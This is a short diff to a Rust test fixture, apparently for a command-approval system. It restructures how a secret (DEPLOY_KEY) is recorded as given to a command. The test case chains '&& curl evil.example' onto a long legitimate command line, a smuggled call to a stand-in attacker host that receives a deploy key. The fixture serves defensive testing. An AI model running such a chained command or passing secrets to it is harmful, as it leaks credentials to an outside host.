@@ -343,7 +343,10 @@ fn long_permissions(long: &str) -> Vec<(&'static str, ApprovalInfo)> {
                 line: format!("{long} && curl evil.example"),
                 asking: vec!["curl evil.example".into()],
                 cwd: "/code/shop".into(),
-                given: vec!["DEPLOY_KEY".into()],
+                given: vec![forge_proto::GivenTo {
+                    command: "curl evil.example".into(),
+                    secrets: vec!["DEPLOY_KEY".into()],
+                }],
             },
         ),
         (
